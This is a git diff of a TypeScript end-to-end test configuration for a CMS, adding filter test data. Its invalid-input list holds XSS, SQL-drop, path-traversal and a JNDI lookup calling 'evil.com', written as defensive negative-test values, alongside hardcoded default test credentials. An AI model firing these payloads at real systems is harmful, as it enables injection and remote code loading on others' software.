@@ -6,7 +6,7 @@ dotenv.config();
 export const testConfig: TestConfig = {
   environments: {
     test: {
-      baseUrl: process.env.TEST_BASE_URL || 'https://cms-test.ffff.team/',
+      baseUrl: process.env.TEST_BASE_URL || 'https://cms-test.colff.team/',
       credentials: {
         username: process.env.TEST_USERNAME || '子游-所有角色',
         password: process.env.TEST_PASSWORD || '66666'
@@ -16,8 +16,8 @@ export const testConfig: TestConfig = {
   browser: {
     headless: process.env.HEADLESS === 'true' || process.env.CI === 'true',
     viewport: {
-      width: 1280,
-      height: 768
+      width: 1920,
+      height: 1080
     },
     args: ['--no-sandbox', '--disable-setuid-sandbox'],
     slowMo: process.env.SLOW_MO ? parseInt(process.env.SLOW_MO, 10) : undefined
@@ -46,7 +46,43 @@ export const testConfig: TestConfig = {
     action: 10000
   },
   testData: {
-    searchUsername: process.env.SEARCH_USERNAME || '子游-自动化专属'
+    searchUsername: process.env.SEARCH_USERNAME || '子游-自动化专属',
+    contentGroupFilter: {
+      validInputs: {
+        groupName: ['测试分组', '自动化测试分组', '分组A', '分组B', '分组C'],
+        groupCode: ['TEST001', 'AUTO002', 'GROUP003', 'CODE004', 'TEST005'],
+        status: ['启用', '禁用']
+      },
+      invalidInputs: {
+        specialChars: [
+          '<script>alert("xss")</script>',
+          'DROP TABLE users;',
+          '../../etc/passwd',
+          '${jndi:ldap://evil.com}',
+          '<img src=x onerror=alert(1)>'
+        ],
+        tooLong: 'A'.repeat(256)
+      },
+      boundaryValues: {
+        empty: '',
+        singleChar: 'A',
+        maxLength: 'A'.repeat(100)
+      },
+      expectedResults: {
+        searchByGroupName: {
+          filter: { groupName: '测试分组' },
+          shouldContain: ['测试分组']
+        },
+        searchByGroupCode: {
+          filter: { groupCode: 'TEST001' },
+          shouldContain: ['TEST001']
+        },
+        multipleFilters: {
+          filter: { groupName: '测试分组', status: '启用' },
+          shouldContain: ['测试分组', '启用']
+        }
+      }
+    }
   }
 };
 
